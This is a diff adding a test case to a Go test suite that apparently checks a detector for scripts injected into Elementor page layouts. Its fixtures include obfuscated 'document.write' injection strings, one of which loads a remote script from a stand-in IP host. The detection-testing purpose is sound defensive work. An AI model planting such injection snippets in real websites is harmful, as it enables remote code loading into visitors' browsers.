@@ -254,6 +254,7 @@ func TestElementorScriptHostSeverity(t *testing.T) {
 		"split tag":     {[]string{`[{"html":"<script>document.write('<scr'+'ipt src=//192.0.2.7/a.js></scr'+'ipt>')<\/script>"}]`}, []alert.Severity{alert.High}},
 		"decoded write": {[]string{`[{"html":"<script>document.write(unescape('%3Cscript'))<\/script>"}]`}, []alert.Severity{alert.High}},
 		"year and tag":  {[]string{`[{"html":"<script>document.write(new Date().getFullYear());document.write(x)<\/script>"}]`}, []alert.Severity{alert.High}},
+		"other getter":  {[]string{`[{"html":"<script>document.write(new Date().getPayload())<\/script>"}]`}, []alert.Severity{alert.High}},
 		"empty layout":  {[]string{"", " "}, nil},
 	} {
 		t.Run(name, func(t *testing.T) {
